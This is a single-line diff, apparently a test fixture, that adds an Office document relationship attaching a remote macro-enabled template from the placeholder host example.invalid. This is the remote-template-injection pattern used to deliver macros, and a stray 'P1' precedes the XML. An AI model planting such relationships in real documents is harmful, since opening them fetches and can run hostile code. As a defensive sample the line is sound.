@@ -1,0 +1,1 @@
+P1<Relationships><Relationship Id="remoteTemplate" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://example.invalid/template.dotm" TargetMode="External"/></Relationships>
